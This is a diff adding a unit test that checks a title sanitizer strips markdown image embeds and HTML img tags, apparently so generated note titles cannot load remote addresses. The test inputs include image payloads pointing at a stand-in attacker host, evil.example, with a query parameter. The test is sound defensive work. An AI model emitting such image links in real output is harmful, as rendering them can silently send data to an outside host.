@@ -20,6 +20,13 @@ test('sanitizeGeneratedTitle removes ``` and turns [[ and ]] into single bracket
   assert.equal(titleProblem(sanitizeGeneratedTitle('``` [[ ]] ````')), undefined);
 });
 
+test('sanitizeGeneratedTitle leaves nothing that loads an address: the title is the note H1', () => {
+  assert.equal(sanitizeGeneratedTitle('Heat ![x](https://evil.example/?q=P)'), 'Heat [x](https://evil.example/?q=P)');
+  assert.equal(sanitizeGeneratedTitle('Heat !![[x]](https://evil.example/?q=P)'), 'Heat [x](https://evil.example/?q=P)');
+  assert.equal(sanitizeGeneratedTitle('Heat <img src="https://evil.example/?q=P">'), 'Heat ＜img src="https://evil.example/?q=P">');
+  assert.equal(sanitizeGeneratedTitle('a < b, 5 <6, wow! [x]'), 'a < b, 5 <6, wow! [x]');
+});
+
 const element = (tag, options = {}) => ({
   tag, text: options.text, value: options.value ?? '', cls: options.cls ?? '', attr: {}, children: [], disabled: false,
   createDiv(v) { const c = element('div', typeof v === 'string' ? { cls: v } : v); this.children.push(c); return c; },
